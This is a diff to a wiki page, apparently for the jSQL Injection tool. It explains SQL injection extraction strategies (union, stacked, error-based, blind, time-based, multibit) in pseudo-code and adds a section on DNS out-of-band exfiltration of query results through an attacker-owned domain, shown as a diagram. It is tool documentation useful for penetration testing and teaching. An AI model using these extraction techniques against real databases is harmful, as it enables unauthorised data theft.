@@ -12,6 +12,8 @@ The simplest strategy shows the rows directly in the source page, the worst usab
 
 The following pseudo-code describes the extraction methods from the simplest to the most convoluted.
 
+<hr>
+
 ## 1. Union — `union [select]`
 Union-based is the standard strategy that extracts the most chars with the least amount of queries.
 
@@ -22,6 +24,8 @@ select row then show row
 ↘️ ~100k chars in 1 request
 ```
 
+<hr>
+
 ## 2. Stack — `; [select]`
 Strategy is basically identical and as efficient as `Union`, though `Stack` feature is not proposed by all engines thus less frequently encountered.
 ```sh
@@ -29,6 +33,8 @@ select row then show row
 
 ↘️ ~100k chars in 1 request
 ```
+
+<hr>
 
 ## 3. Error — `cast([select] as numeric)`
 Database engines may contain buggy syntax processor which can be triggered by a specific forged SQL query. The result appears directly in the error message returned by the database, however with a size reduced significantly.
@@ -39,6 +45,8 @@ select row then show row in internal error message
 
 ↘️ ~100 chars in 1 request
 ```
+
+<hr>
 
 ## 4. Blind — `and [select]=true`
 You may not get the result directly in the response for various reasons, nevertheless the target may still answer back to your query and display a specific given text for a specific query.
@@ -80,6 +88,8 @@ else 🔴 show page B
 ➡️ pages:🟢➡️🔴➡️🟢➡️... ➡️ ascii:97 ➡️ char:'a' in 7 requests
 ```
 
+<hr>
+
 ## 5. Time — `and if([select], sleep())`
 When the target does not even return anything in the page, no SQL result, no specific text related to the query, you can still create statement confirmation for `Yes` or `No` with the delay required by the target to answer.
 
@@ -99,6 +109,8 @@ then 🟢 sleep 5s
 else 🔴 no sleep
 ```
 
+<hr>
+
 ## 6. Multibit — `and id=[select]`
 Bitwise representation of chars can be processed more efficiently than `Blind` if you can get groups of bits, yet the target requires a set of 7 distinct responses to match any of the possible groups of `Yes` and `No` combination.
 
@@ -114,9 +126,52 @@ else if Nth bit-group of char X in row is 111 then 🟢🟢🟢 show page G
 ➡️ pages:🔴🔴🟢;🟢🔴🔴;🔴🔴🟢 ➡️ bin:1100001 ➡️ ascii:97 ➡️ char:'a' in 3 requests
 ```
 
+<hr>
+
 ## 7. Dns — `and call(result.bob.com)`
 
-🔄 Work in progress...
+This definitive out-of-band strategy runs a query that calls your web domain with the SQL results as a subdomain, your domain then forward the Dns query to your machine that runs a local Dns server embedded into jSQL.
+
+Multiple factors limit the content like the domain length and chars but aggregating all the chunks is still faster than querying all bits.
+
+To test it locally just set your system Dns address to your computer address instead of the usual box address.
+```mermaid
+graph
+subgraph Registrar
+    registrar([bob.com ➡️ 1.2.3.4])
+end
+subgraph "Apache PHP"
+    mysql[(MySQL)]
+end  
+subgraph jSQL Injection on 1.2.3.4
+    gui(GUI)
+    direction TB
+    model("💉Model")
+    dns("Dns on :53")
+end
+
+gui -.-> model
+mysql -. "2️⃣ call<br>result.bob.com" .-> registrar
+registrar -. 3️⃣ forward .-> dns
+model -. "1️⃣ select result.bob.com" .-> mysql
+dns -.-> model
+```
+
+<hr>
+
+## Summary
+
+||Speed|Read<br>bits|Page<br>Diff|Show<br>rows|Show on<br>`INSERT`|Show on<br>`UPDATE`|Show on<br>`DELETE`|Show on<br>`ORDER BY`
+|-:|:-:|:-:|:-:|:-:|:-:|:-:|:-:|:-:|
+|`Time bin`|:snail::snail::snail:|||❌|❌|❌|❌|❌
+|`Time bit`|:snail::snail::snail:|✔||❌|❌|❌|❌|❌
+|`Blind bin`|:snail::snail:||✔|❌|❌|❌|❌|❌
+|`Blind bit`|:snail::snail:|✔|✔|❌|❌|❌|❌|❌
+|`Multibit`|:snail:|✔|✔|❌|❌|❌|❌|❌
+|`Dns`|:zap:|||✔|✔|✔|✔|✔
+|`Error`|:zap::zap:|||✔|✔|✔|✔|✔
+|`Stack`|:zap::zap::zap:|||(✔)|❌|❌|❌|❌
+|`Union`|:zap::zap::zap:|||✔|❌|❌|❌|❌
 
 ## Other strategies (not implemented yet)
 * DNS: mount a DNS server, inject target with calls to the DNS server subdomain then get result from DNS logs
@@ -124,18 +179,5 @@ else if Nth bit-group of char X in row is 111 then 🟢🟢🟢 show page G
 * Duality: combine `Time` with `Blind` to extract 2 bits directly
 * Ascii: convert each char to ASCII code and open matching page id similarly to `Multibit`
 
-## Summary
-
-||Speed|Read<br>bits|Page<br>Diff|Show<br>rows|Show on<br>`INSERT`|Show on<br>`UPDATE`|Show on<br>`DELETE`
-|-:|:-:|:-:|:-:|:-:|:-:|:-:|:-:|
-|`Time bin`|:snail::snail::snail:|||❌|❌|❌|❌
-|`Time bit`|:snail::snail::snail:|✔||❌|❌|❌|❌
-|`Blind bin`|:snail::snail:||✔|❌|❌|❌|❌
-|`Blind bit`|:snail::snail:|✔|✔|❌|❌|❌|❌
-|`Multibit`|:snail:|✔|✔|❌|❌|❌|❌
-|`Dns`|:zap:|||✔|✔|✔|✔
-|`Error`|:zap::zap:|||✔|✔|✔|✔
-|`Stack`|:zap::zap::zap:|||(✔)|❌|❌|❌
-|`Union`|:zap::zap::zap:|||✔|❌|❌|❌
 ___
 <div align=right>Previous topic: [[General]], Next topic: [[Insight]]</div>
